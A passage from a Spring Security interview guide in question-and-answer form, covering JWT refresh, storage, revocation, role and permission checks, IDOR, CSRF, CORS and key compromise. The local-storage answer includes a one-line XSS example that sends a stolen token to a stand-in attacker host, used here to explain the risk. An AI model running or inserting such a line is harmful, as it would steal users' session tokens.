+| 15 minutes | Up to 15 minutes | Same, if refresh works silently |
+| 1 minute | Up to a minute | Too many refresh calls |
+
+There is a second reason that people forget. **Roles are copied into the token.** If an admin loses their rights at 10:00, the token still says ADMIN until it expires. With 15 minutes, the change takes effect quickly.
+
+For a finance application I would choose **5 to 15 minutes**, with refresh in the background. For very sensitive actions, such as changing bank details, I would ask for the password or a second factor again, whatever the token says.
+
+? How does the refresh token workflow work in your project?
+
+When the access token expires, the client uses the refresh token to get a new pair, without asking the user to log in.
+
+![Refresh with rotation](img/pa-32.jpg)
+
+I would build it with **rotation**: every refresh token works only once.
+1. An API call returns 401 because the access token has expired.
+2. The front end calls `/api/auth/refresh`, and the browser sends the refresh cookie.
+3. The server finds the hash of the token and checks that it is not expired, used or cancelled.
+4. It marks the old one as used, and issues a **new access token and a new refresh token**.
+5. The front end repeats the original request.
+
+The benefit of rotation is that it **detects theft**. If a token that was already used arrives again, two parties have it. I cannot know which one is the thief, so I cancel the whole family and both must log in again.
+
+One practical problem: a page may send five calls that all fail at once. The front end must refresh **only once** and let the others wait, for example with one shared promise in an Axios interceptor. Otherwise rotation sees the second call as theft.
+
+? Where do you store JWT tokens on the frontend, and why?
+
+My preferred setup for a React or Angular application is:
+
+| Token | Where | Why |
+| Access token | In memory, in a JavaScript variable | Gone when the tab closes, not lying in storage |
+| Refresh token | Cookie with `HttpOnly`, `Secure`, `SameSite=Strict` | JavaScript cannot read it |
+
+```java
+ResponseCookie cookie = ResponseCookie.from("refresh_token", token)
+    .httpOnly(true).secure(true).sameSite("Strict")
+    .path("/api/auth").maxAge(Duration.ofDays(7))
+    .build();
+```
+
+After a page reload the variable is empty, so the application calls the refresh endpoint once and continues. The user does not notice.
+
+| Option | Read by an XSS script | CSRF risk |
+| Local storage | Yes | No |
+| Session storage | Yes | No |
+| Memory | Harder | No |
+| HttpOnly cookie | No | Yes, needs SameSite or a CSRF token |
+
+For high-security applications there is an even safer choice, the **backend for frontend**. The tokens stay on the server, and the browser only has a session cookie.
+
+? What are the security risks of storing JWT tokens in local storage?
+
+The main risk is **XSS**. Any JavaScript running on our page can read local storage. One harmful script, even inside an infected npm package, is enough:
+
+```js
+fetch("https://attacker.example/steal?t=" + localStorage.getItem("token"));
+```
+
+The attacker then uses the token from their own computer.
+
+| Risk | Reason |
+| Any script can read it | There is no protection like `HttpOnly` |
+| It never expires by itself | It stays after the browser is closed |
+| Shared computers | The next person may find it |
+| Third-party scripts | Analytics and chat widgets have the same access |
+
+To be fair, an HttpOnly cookie does not make XSS harmless. The script can still send requests **while the page is open**. But it cannot take the token away and use it for days, which is a big difference.
+
+So the order is: prevent XSS first, keep tokens out of local storage second, and keep them short-lived third.
+
+? What is the difference between signing and encrypting a JWT?
+
+Signing protects against **change**. Encryption protects against **reading**.
+
+| Point | Signed (JWS) | Encrypted (JWE) |
+| Goal | Integrity and origin | Secrecy |
+| Can the content be read? | Yes, by anyone | Only with the key |
+| Number of parts | 3 | 5 |
+| How common | Almost every JWT | Rare |
+
+A signed token is like a **postcard with an official stamp**. Everyone can read it, but nobody can change it unnoticed. An encrypted one is a **sealed envelope**.
+
+Normally I use signing only, with HTTPS protecting the token on the way. If someone asks me to encrypt the token because it contains sensitive data, my first question is whether that data must be in there at all. Usually an ID is enough, and the server looks up the rest.
+
+If both are really needed, the token is **signed first and then encrypted**.
+
+? What is the difference between HS256 and RS256 algorithms?
+
+The difference is **how many keys there are and who holds them**.
+
+| Point | HS256 | RS256 |
+| Type | Symmetric | Asymmetric |
+| Keys | One shared secret | A private and a public key |
+| Who can create tokens | Everyone who can check them | Only the owner of the private key |
+| Speed | Very fast | Signing is slower, checking is fast |
+| Token size | Smaller | Larger |
+| Best for | One application | Many services |
+
+With HS256, every service that checks tokens needs the secret, so **every service could also create one**. If the smallest service is hacked, the attacker can issue admin tokens.
+
+With RS256, only the login server has the private key. The others download the **public key** from a JWKS address, and publishing that key is harmless.
+
+![HS256 shares one secret, RS256 shares only a public key](img/pa-33.jpg)
+
+So for microservices I choose **RS256**, or **ES256**, which uses much smaller keys and signatures. For a single application, HS256 with a strong random secret is fine.
+
+? How do you handle an expired JWT token?
+
+An expired token is **normal**, not an error, so the user should not notice.
+
+**On the server:** the check fails with `ExpiredJwtException`. I return 401 with a clear reason, so the client knows that a refresh makes sense:
+
+```text
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Bearer error="invalid_token", error_description="Token expired"
+```
+
+**On the client:** an interceptor catches the 401, refreshes once and repeats the request. If the refresh also fails, it goes to the login page and keeps the current address, so the user returns to the same screen.
+
+```js
+let refreshing = null;
+
+api.interceptors.response.use(r => r, async error => {
+  const original = error.config;
+  if (error.response?.status !== 401 || original._retried
+      || original.url.includes("/auth/")) throw error;
+  original._retried = true;                              // never loop
+  refreshing ??= refreshToken().finally(() => { refreshing = null; });
+  original.headers.Authorization = `Bearer ${await refreshing}`;
+  return api(original);
+});
+```
+
+I allow a small **clock difference** of about 30 to 60 seconds between servers. Spring's decoder accepts 60 seconds by default, while JJWT accepts none unless I set it.
+
+? How do you invalidate a JWT token before its expiration time?
+
+A pure JWT cannot be cancelled, so I need to **keep a little information on the server**. There are four options:
+
+| Option | How | Cost |
+| Short lifetime | Wait a few minutes | Not immediate |
+| Block list | Store the `jti` in Redis until it expires | One lookup per request |
+| Token version | A number on the user, copied into the token | One lookup, cancels all tokens of the user |
+| Change the signing key | All tokens become invalid | Everyone must log in again |
+
+```java
+public void revoke(Claims claims) {
+    Duration left = Duration.between(Instant.now(), claims.getExpiration().toInstant());
+    if (left.isPositive()) {
+        redis.opsForValue().set("revoked:" + claims.getId(), "1", left);  // deletes itself
+    }
+}
+```
+
+Because the entry is removed when the token would have expired anyway, the list stays small.
+
+| Situation | What I would use |
+| Normal logout | Delete the refresh token, block the access token |
+| Password changed or user blocked | Raise the token version |
+| Signing key stolen | Change the key |
+
+Yes, this gives up some of the stateless idea. For financial data, being able to stop a token **now** is worth one fast Redis call.
+
+? How would you implement logout when using stateless JWT authentication?
+
+With a session, logout deletes the session. With JWT, there is nothing on the server to delete, so I do it in three steps:
+
+![Logout with JWT](img/pa-34.jpg)
+
+1. **Client:** forget the access token.
+2. **Server:** cancel the refresh token in the database and delete its cookie. From now on, no new access token can be created.
+3. **Server, for sensitive systems:** put the `jti` of the access token on a block list in Redis until it expires.
+
+```java
+@PostMapping("/api/auth/logout")
+public ResponseEntity<Void> logout(
+        @CookieValue(name = "refresh_token", required = false) String refreshToken) {
+    if (refreshToken != null) refreshTokenService.revoke(refreshToken);
+    ResponseCookie gone = ResponseCookie.from("refresh_token", "")
+        .httpOnly(true).secure(true).sameSite("Strict").path("/api/auth").maxAge(0).build();
+    return ResponseEntity.noContent()
+        .header(HttpHeaders.SET_COOKIE, gone.toString()).build();
+}
+```
+
+The common mistake is to do **only step one**. The user thinks they are logged out, but anyone with a copy of the token can continue.
+
+I would also offer "log out from all devices", which cancels every refresh token of that user.
+
+@12
+
+? How did you implement role-based access control in your project?
+
+On the equity platform, role-based access was needed because the **Admin portal** and the **Participant portal** serve very different users. I implemented authentication, authorization and role-based access controls to protect the endpoints. The model is:
+
+![Users have roles, roles have permissions](img/pa-35.jpg)
+
+1. **Tables:** users, roles, permissions, and the two linking tables between them.
+2. **At login,** the roles are loaded and written into the token.
+3. **On the URL,** a broad rule: `/api/admin/**` needs ADMIN.
+4. **On the method,** an exact rule with `@PreAuthorize`.
+5. **On the data,** an ownership check, so a participant sees only their own records.
+
+| Function | Admin | Participant |
+| Create grants | Yes | No |
+| Process awards | Yes | No |
+| See own grants and vesting | Yes | Yes, own only |
+| Download own tax slip | Yes | Yes, own only |
+| Run client reports | Yes | No |
+
+In the user interface, I hide what a user may not do. That is only for **convenience**. The real protection is always on the server.
+
+? What is the difference between roles and authorities in Spring Security?
+
+Technically they are **the same thing**. Both are a `GrantedAuthority`, which is just text. The difference is the `ROLE_` prefix and how we use them.
+
+| Point | Role | Authority |
+| Meaning | Who you are | What you can do |
+| Example | `ROLE_ADMIN` | `grant:create` |
+| Detail | Broad | Fine |
+| Check | `hasRole('ADMIN')` | `hasAuthority('grant:create')` |
+| Prefix | Added automatically | None |
+
+So these two lines are identical:
+
+```java
+.requestMatchers("/api/admin/**").hasRole("ADMIN")
+.requestMatchers("/api/admin/**").hasAuthority("ROLE_ADMIN")
+```
+
+The typical bug is a **missing prefix**. The database holds `ADMIN`, the code checks `hasRole("ADMIN")`, Spring looks for `ROLE_ADMIN`, and everybody gets 403. When someone reports a strange 403, that is the first thing I check.
+
+? How do you restrict an API to ADMIN users only?
+
+I do it at two levels, so that one mistake does not open the door.
+
+**1. On the URL**, in the filter chain:
+
+```java
+.authorizeHttpRequests(auth -> auth
+    .requestMatchers("/api/admin/**").hasRole("ADMIN")
+    .requestMatchers(HttpMethod.DELETE, "/api/grants/**").hasRole("ADMIN")
+    .anyRequest().authenticated())
+```
+
+**2. On the method:**
+
+```java
+@PreAuthorize("hasRole('ADMIN')")
+public void cancelGrant(Long grantId) {
+    grantRepo.findById(grantId).orElseThrow().cancel();
+}
+```
+
+The URL rule protects a whole area. The method rule still protects the operation if someone later calls it from a new controller.
+
+**3. And a test**, because a security rule without a test can disappear without anyone noticing:
+
+```java
+@Test
+@WithMockUser(roles = "PARTICIPANT")
+void participantCannotDeleteGrant() throws Exception {
+    mvc.perform(delete("/api/grants/1")).andExpect(status().isForbidden());
+}
+```
+
+I end the rules with `anyRequest().authenticated()`, or even `denyAll()`. A forgotten endpoint is then closed, not open.
+
+? Explain the use of @PreAuthorize and @Secured.
+
+Both protect a **method**, but `@PreAuthorize` can do more.
+
+| Point | @PreAuthorize | @Secured |
+| Accepts | An expression | Only a list of role names |
+| AND conditions | Yes | No, a list means OR |
+| Can use method arguments | Yes | No |
+| Prefix | `hasRole('ADMIN')` | Full name: `ROLE_ADMIN` |
+| Switched on by | `@EnableMethodSecurity` | `@EnableMethodSecurity(securedEnabled = true)` |
+
+```java
+@Secured("ROLE_ADMIN")
+public void closePlan(Long planId) { planRepo.close(planId); }
+
+@PreAuthorize("hasRole('ADMIN') or #participantId == principal.participantId")
+public List<Grant> grantsOf(Long participantId) {
+    return grantRepo.findByParticipantId(participantId);
+}
+```
+
+The second example is the reason I prefer `@PreAuthorize`. It says "admins, **or the person themselves**", which `@Secured` cannot express.
+
+There is also `@PostAuthorize`, which checks after the method has run and can look at the result. I use it only for reading, because by then the method has already done its work.
+
+? How do you implement method-level security in Spring Boot?
+
+First I switch it on with `@EnableMethodSecurity`. Then I put the annotation on the **service** method:
+
+```java
+@Service
+public class AwardService {
+
+    @PreAuthorize("hasAuthority('award:release')")
+    public void release(Long awardId) {
+        awardRepo.findById(awardId).orElseThrow().markReleased();
+    }
+
+    @PreAuthorize("@access.ownsGrant(authentication, #grantId)")
+    public Grant getGrant(Long grantId) {
+        return grantRepo.findById(grantId).orElseThrow();
+    }
+
+    private final AwardRepository awardRepo;
+    private final GrantRepository grantRepo;
+    AwardService(AwardRepository a, GrantRepository g) { awardRepo = a; grantRepo = g; }
+}
+```
+
+For longer rules I call a bean, such as `@access` above, so the logic is in normal Java and can be unit tested. A long expression in an annotation cannot be read or tested well.
+
+It works through a **proxy**: Spring wraps the service and checks before calling the real method. So the same limits apply as for `@Transactional`:
+- A call from another method **in the same class** skips the check.
+- Private methods are not protected.
+
+I protect the service, not only the controller, because a service can also be reached from a scheduled job, a message listener or a second controller.
+
+? How do you handle multiple roles for a single user?
+
+A user and a role have a **many-to-many** relationship. The user simply receives the **combined rights** of all their roles.
+
+```java
+@Entity
+public class AppUser {
+    @Id private Long id;
+    private String username;
+
+    @ManyToMany
+    @JoinTable(name = "user_role",
+        joinColumns = @JoinColumn(name = "user_id"),
+        inverseJoinColumns = @JoinColumn(name = "role_id"))
+    private Set<Role> roles = new HashSet<>();
+
+    public Set<GrantedAuthority> toAuthorities() {
+        Set<GrantedAuthority> result = new HashSet<>();
+        for (Role role : roles) {
+            result.add(new SimpleGrantedAuthority("ROLE_" + role.getName()));
+            role.getPermissions().forEach(p -> result.add(new SimpleGrantedAuthority(p)));
+        }
+        return result;
+    }
+}
+```
+
+In the rules, I use `hasAnyRole("ADMIN", "MANAGER")` when one is enough.
+
+A good example from my domain is that an **administrator can also be an employee with shares of their own**, so they have both ADMIN and PARTICIPANT. This raises a real question: should they be able to approve their own award? It should be **no**. So combining roles is not enough. A rule such as "the approver must not be the owner" has to be in the business logic.
+
+? How do you implement permission-based authorization instead of role-based authorization?
+
+Instead of asking "is this user a manager?", the code asks "**may this user approve awards?**" Roles become just a way to group permissions.
+
+| Role | Permissions |
+| ADMIN | `grant:read`, `grant:create`, `award:release`, `report:run` |
+| MANAGER | `grant:read`, `award:approve`, `report:run` |
+| PARTICIPANT | `grant:read:own` |
+
+```java
+@PreAuthorize("hasAuthority('award:release')")     // and not hasRole('ADMIN')
+public void release(Long awardId) {
+    awardService.release(awardId);
+}
+```
+
+The advantage appears when the business changes. If they say "managers may now run reports too", I add **one row in a table**. With role checks, I would search the code for every `hasRole('ADMIN')`, change it and release again.
+
+| Point | Role-based | Permission-based |
+| Setup | Simple | More tables |
+| A change needs | Code and a release | A data change |
+| Best for | 2 or 3 fixed roles | Many or changing roles |
+
+When the decision depends on the **data**, for example "only for clients in my region", neither is enough. Then I add a check in a bean or a `PermissionEvaluator`.
+
+? How do you prevent users from accessing another user's data by changing an ID in the API URL?
+
+This attack is called **IDOR**, insecure direct object reference. The user calls `/api/grants/101`, changes it to `/api/grants/102`, and sees somebody else's grant. The token is valid and the role is right, so role checks do not help.
+
+![The role check passes, the ownership check stops it](img/pa-36.jpg)
+
+The best protection is to put the **owner into the query**:
+
+```java
+@GetMapping("/api/grants/{id}")
+public GrantDto get(@PathVariable Long id, @AuthenticationPrincipal AppUserPrincipal me) {
+    return grantRepo.findByIdAndParticipantId(id, me.getParticipantId())
+        .map(GrantDto::from)
+        .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));
+}
+```
+1. The user's identity comes **from the token**, never from the URL or the request body.
+2. I return **404, not 403**, so the attacker does not learn that the record exists.
+3. Where possible, I avoid the ID completely: `/api/me/grants`.
+4. I write a test in which user A asks for the record of user B.
+
+Random UUIDs make guessing harder but are **not protection**. An ID can still leak through a log or a shared link.
+
+On an equity platform this is the most serious one for me. One missing check would show a colleague's shares and income.
+
+? How do you manage role and permission changes without forcing users to log in again?
+
+The problem is that the roles are **copied into the token** at login, so a change in the database is not seen until a new token is issued.
+
+| Option | Change is visible | Cost |
+| Short token, reload the roles at refresh | Within 5 to 15 minutes | None |
+| Permission version in the token | At once | One Redis lookup |
+| Only the user ID in the token, roles from a cache | At once | One Redis lookup |
+
+My choice would be the first one as a base: **at each refresh, read the roles again from the database**. The user continues to work, and their next token has the new roles.
+
+For cases that cannot wait, such as removing access from someone who is leaving, I add the version:
+1. The user record has a `perm_version`, for example 7, and it is also written into the token.
+2. When an admin changes the roles, it becomes 8, in the database and in Redis.
+3. The next request has a token with 7. The server answers 401.
+4. The front end refreshes silently and receives a token with version 8 and the new roles.
+
+The user is never sent to the login page. They only notice that a menu has appeared or disappeared.
+
+? How would you implement different access levels for Admin, Manager and Employee?
+
+I would combine a role hierarchy, permissions and data scope, because the three levels differ in **what** they can do and in **whose data** they can see.
+
+| Function | Admin | Manager | Employee |
+| See own data | Yes | Yes | Yes |
+| See the team's data | Yes | Own team only | No |
+| Approve requests | Yes | Own team only | No |
+| Manage users and settings | Yes | No | No |
+
+A **role hierarchy** avoids repeating the roles everywhere:
+
+```java
+@Bean
+static RoleHierarchy roleHierarchy() {
+    return RoleHierarchyImpl.withDefaultRolePrefix()
+        .role("ADMIN").implies("MANAGER")
+        .role("MANAGER").implies("EMPLOYEE")
+        .build();
+}
+
+@Bean
+static MethodSecurityExpressionHandler expressionHandler(RoleHierarchy hierarchy) {
+    var handler = new DefaultMethodSecurityExpressionHandler();
+    handler.setRoleHierarchy(hierarchy);
+    return handler;
+}
+```
+
+The **scope** needs a data check, because `hasRole('MANAGER')` does not say manager of whom:
+
+```java
+@PreAuthorize("hasRole('ADMIN') or "
+    + "(hasRole('MANAGER') and @access.managesEmployee(authentication, #employeeId))")
+public EmployeeDto view(Long employeeId) {
+    return employeeService.find(employeeId);
+}
+```
+
+I would then write one test for each cell of the table above. It takes an hour and catches almost every access mistake.
+
+@13
+
+? What happens if two users use the same JWT token simultaneously?
+
+**Both will work.** The server sees a valid signature and an expiry in the future. It cannot know that two different people are sending the token.
+
+This is what **bearer** token means: whoever carries it can use it, like cash.
+
+| Case | Is it a problem? |
+| Same user, two browser tabs | No, completely normal |
+| A user shares the token with a colleague | Yes, the audit shows the wrong person |
+| The token was stolen | Yes, a serious one |
+
+How I reduce the risk:
+1. HTTPS everywhere, and safe storage in the browser.
+2. Short lifetime.
+3. Refresh token rotation, which **notices** when two parties use the same one.
+4. Alerts on unusual use, such as two countries within ten minutes.
+5. For very sensitive systems, **bind the token to the client** using DPoP or mutual TLS. A copied token is then useless without the private key.
+
+I would not simply tie the token to an **IP address**. Mobile users change their address all the time, and a whole office can share one.
+
+If the business allows only one session per user, I store the current session ID on the server and accept only tokens that carry it.
+
+? How do you protect your application against brute-force login attacks?
+
+I use **several layers**, because each one alone can be avoided.
+
+| Layer | What it does |
+| Rate limit by IP address | Stops one computer trying thousands of passwords |
+| Rate limit by username | Stops many computers attacking one account |
+| Growing delay | 1, 2, 4, 8 seconds after each failure |
+| CAPTCHA after a few failures | Stops scripts |
+| Multi-factor authentication | A correct password alone is not enough |
+| BCrypt | Makes each attempt cost time |
+| Same error for every failure | Does not reveal which usernames exist |
+| Alerts | We notice an attack while it is happening |
+
+```java
+public void checkAllowed(String username, String ip) {
+    if (increment("login:ip:" + ip) > 50 || increment("login:user:" + username) > 10)
+        throw new ResponseStatusException(HttpStatus.TOO_MANY_REQUESTS);
+}
+
+private long increment(String key) {
+    redis.opsForValue().setIfAbsent(key, "0", Duration.ofMinutes(15));  // starts the window
+    return Optional.ofNullable(redis.opsForValue().increment(key)).orElse(0L);
+}
+```
+
+The counter is in **Redis** and not in memory, because with several instances an attacker would get a fresh limit on each.
+
+There are two other attacks to mention. **Credential stuffing** uses real passwords leaked from other sites. **Password spraying** tries one common password on many accounts, so a limit per account does not see it. MFA is the best answer to both.
+
+? How do you implement account locking after multiple failed login attempts?
+
+I count failures and lock the account **for a limited time**. Spring's login events make this easy:
+
+```java
+@Component
+public class LoginAttemptListener {
+    private static final int MAX_ATTEMPTS = 5;
+    private final UserRepository users;
+    LoginAttemptListener(UserRepository users) { this.users = users; }
+
+    @EventListener
+    @Transactional
+    public void onFailure(AuthenticationFailureBadCredentialsEvent event) {
+        users.findByUsername(event.getAuthentication().getName()).ifPresent(u -> {
+            u.setFailedAttempts(u.getFailedAttempts() + 1);
+            if (u.getFailedAttempts() >= MAX_ATTEMPTS)
+                u.setLockedUntil(Instant.now().plus(15, ChronoUnit.MINUTES));
+        });
+    }
+
+    @EventListener
+    @Transactional
+    public void onSuccess(AuthenticationSuccessEvent event) {
+        users.findByUsername(event.getAuthentication().getName()).ifPresent(u -> {
+            u.setFailedAttempts(0);
+            u.setLockedUntil(null);
+        });
+    }
+}
+```
+
+`UserDetails.isAccountNonLocked()` then compares `lockedUntil` with the current time, and Spring rejects the login by itself.
+
+![Account lock with automatic release](img/pa-37.jpg)
+
+Two decisions I would explain:
+- **Automatic release after 15 minutes**, not a permanent lock. Otherwise an attacker can lock every user out on purpose, by entering wrong passwords.
+- The user receives an **email** about the lock, because it may not have been them.
+
+**Good to know:** If the token check also publishes success events, as Spring's resource server does, react only to password logins. Otherwise any open session keeps resetting the counter.
+
+? What is CSRF, and why is it important in web applications?
+
+CSRF means **cross-site request forgery**. Another website makes the user's browser send a request to our application, and the browser **adds our cookie automatically**.
+
+![How a CSRF attack works](img/pa-38.jpg)
+
+Say an admin is logged in to our portal with a session cookie, and opens a bad page in another tab. That page contains a hidden form that posts to our "release award" address. The browser sends it with the admin's cookie, and our server believes that the admin did it.
+
+| Protection | How it works |
+| CSRF token | A random value in our page that the other site cannot read |
+| `SameSite` cookie | The browser does not send the cookie from other sites |
+| Ask again | Password or code for critical actions |
+| GET never changes data | A link or image cannot cause an action |
+
+**When do I need it?**
+
+| Login method | CSRF protection |
+| Session cookie, such as JSP and Struts pages | **Yes** |
+| JWT in the `Authorization` header | No, the browser does not add it by itself |
+| JWT in a cookie | **Yes** |
+
+So `csrf.disable()` is right only for the second row of this table. Turning it off without knowing the reason is a warning sign in a review. In Spring Security 7, `csrf(c -> c.spa())` gives a ready-made setup for single-page applications that use cookies.
+
+? What is CORS, and how did you configure it in your project?
+
+Browsers follow the **same-origin rule**: a page from `portal.example.com` cannot read answers from `api.example.com`. CORS is how the API says "**this other origin is allowed**".
+
+```java
+@Bean
+CorsConfigurationSource corsConfigurationSource() {
+    CorsConfiguration config = new CorsConfiguration();
+    config.setAllowedOrigins(List.of("https://portal.example.com"));   // exact, no *
+    config.setAllowedMethods(List.of("GET", "POST", "PUT", "DELETE"));
+    config.setAllowedHeaders(List.of("Authorization", "Content-Type"));
+    config.setAllowCredentials(true);
+    config.setMaxAge(3600L);
+    UrlBasedCorsConfigurationSource source = new UrlBasedCorsConfigurationSource();
+    source.registerCorsConfiguration("/api/**", config);
+    return source;
+}
+```
+
+Before many requests, the browser sends an `OPTIONS` request, called a **preflight**, to ask for permission. It has no token. So CORS must be handled **before authentication**. That is why I need `.cors(...)` in the security chain, and a missing one is the usual cause of "it works in Postman but not in the browser".
+
+| Point | CORS | CSRF |
+| What it is | Permission to read across origins | An attack |
+| Who enforces it | The browser | Our server |
+| If set up wrongly | Other sites can read our data | Other sites can act as our user |
+
+CORS is **not** protection for the API. Postman and other servers ignore it completely. The allowed origins differ by environment, so they come from configuration.
+
+? How do you prevent SQL injection and XSS attacks in your application?
+
+**SQL injection** mixes input into the command. **XSS** mixes input into the page. The idea behind both protections is the same: **keep data and code apart**.
+
+| SQL injection | XSS |
+| Parameters in JPA, `PreparedStatement` | React and Angular escape by default |
+| Never join text into SQL | Avoid `dangerouslySetInnerHTML` and `innerHTML` |
+| A fixed list for column names in sorting | `<c:out>` in JSP pages |
+| Database user with minimum rights | Content Security Policy header |
+| Input checks with Bean Validation | HttpOnly cookies limit the damage |
+
+**Sorting** is the hole that is often forgotten. A column name cannot be a parameter, so I use a fixed list:
+
+```java
+private static final Map<String, String> SORTABLE =
+    Map.of("date", "award_date", "shares", "shares");
+
+String column = Optional.ofNullable(SORTABLE.get(requestedSort))
+    .orElseThrow(() -> new IllegalArgumentException("Unknown sort field"));
+```
+
+And the security header:
+
+```java
+http.headers(h -> h.contentSecurityPolicy(
+    csp -> csp.policyDirectives("default-src 'self'; object-src 'none'; frame-ancestors 'none'")));
+```
+
+JPA is not automatic protection. A query **built by joining strings** can still be attacked, even in JPQL. I look for `"+"` inside queries in every code review.
+
+Where users may enter formatted text, I clean it with a library such as the OWASP Java HTML Sanitizer. I do not write my own filter.
+
+? How do you securely communicate between microservices?
+
+I use two different tokens, depending on who started the call.
+
+| Situation | Token |
+| A user clicked something | The user's JWT is passed on, or exchanged for a narrower one |
+| A scheduled job or an event | The service's own token through **client credentials** |
+
+![Service to service with client credentials](img/pa-39.jpg)
+
+1. The report service asks the login server for a token with its own ID and secret.
+2. It receives a short token with only one scope, for example `awards.read`.
+3. It calls the award service with that token.
+4. The award service checks the signature, the audience and the scope.
+
+```java
+@Bean
+SecurityFilterChain internal(HttpSecurity http) throws Exception {
+    return http.securityMatcher("/internal/**")
+        .csrf(csrf -> csrf.disable())
+        .authorizeHttpRequests(a -> a.anyRequest().hasAuthority("SCOPE_awards.read"))
+        .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()))
+        .build();
+}
+```
+
+On top of that comes TLS, or **mutual TLS** when both sides must prove who they are.
+
+What I do **not** accept is a shared fixed API key in every service, or "it is internal, so we trust it". If one service is broken into, the attacker should not get the rest for free.
+
+? How do you handle JWT authentication in an API Gateway architecture?
+
+The gateway makes the **first check**, and each service makes the **final decision**.
+
+![JWT checked at the gateway and again in the service](img/pa-40.jpg)
+
+| Check | Gateway | Service |
+| Signature and expiry | Yes | Yes, again |
+| Rate limit | Yes | No |
+| Broad rules, such as admin paths | Yes | Yes |
+| Role for this operation | No | Yes |
+| Does this record belong to the user? | No | Yes |
+
+There are two ways to pass the identity on:
+1. **Forward the JWT.** Each service checks it with the public key. This is my choice.
+2. **Send headers** such as `X-User-Id`. Simple, but if someone reaches the service directly, they can write any user ID there.
+
+If headers are used, the gateway must **remove those headers from incoming requests**, and the network must allow only the gateway to call the services.
+
+Checking twice sounds like waste, but with RS256 the public key is cached and the check takes well under a millisecond. It means that a mistake in the gateway does not open the whole system.
+
+The gateway should not know that "a participant can see only their own grants". That is business knowledge and it stays in the grant service.
+
+? How do you manage secret keys and JWT signing keys across development, testing and production environments?
+
+The first rule: keys are **never in the code, never in Git, and never the same in two environments**. If they were shared, someone with access to test could create a valid production token.
+
+| Environment | Where the key is | Who can read it |
+| Developer machine | A local throwaway key | The developer |
+| Test and staging | Vault, own path | The pipeline and the test services |
+| Production | Vault, AWS Secrets Manager or KMS | Only the login service |
+
+```yaml
+app:
+  jwt:
+    secret: ${JWT_SECRET}      # injected at runtime, no default value
+```
+
+I leave out the default value on purpose. If the secret is missing, the application must **not start**, and it must not quietly continue with "changeit".
+
+**Changing keys without logging users out** works with the `kid` in the header:
+
+![Changing a signing key without downtime](img/pa-41.jpg)
+
+1. Publish the new public key next to the old one.
+2. Wait until all services have loaded it.
+3. Start signing with the new key.
+4. When the last old token has expired, remove the old key.
+
+The safest version is a key that lives in **KMS or an HSM**. The application asks for a signature and never sees the private key itself. A tool such as gitleaks in the pipeline stops secrets from reaching Git.
+
+? If your JWT signing key is compromised, what steps would you take to secure the application?
+
+This is the most serious case, because the attacker can create a **valid token for any user, including an admin**. I would treat it as a major incident and act in this order.
+
+![Response to a stolen signing key](img/pa-42.jpg)
+
+1. **Replace the key now.** Create a new one and remove the old one **at once**, with no overlap. All existing tokens stop working and everybody logs in again. That is the price, and it is right here.
+2. **Clear cached keys.** Services keep the public key in memory, so they must reload it. Otherwise they still accept the attacker's tokens.
+3. **Cancel all refresh tokens**, because the attacker may have used a false token to get a real session.
+4. **Look for misuse.** Search for tokens with an unknown `jti`, users who never logged in, new admin accounts, unusual exports.
+5. **Find the leak.** Git history, logs, a former employee, the pipeline? Without this step, the new key is stolen in the same way.
+6. **Inform** the security team, management, legal and compliance. With financial data there may be a legal duty to report it.
+7. **Prevent it.** Use RS256 so only one service has the private key, move it to KMS, rotate regularly, scan for secrets.
+
+| Normal rotation | Emergency |
+| Old and new key overlap | The old key is removed at once |
+| Users notice nothing | Everyone logs in again |
+| Planned | Needs a written plan that was practised |
+
+I would finish with this point: the plan must exist **before** the incident. If changing the key needs a code release, then the first improvement is to make it a configuration change.
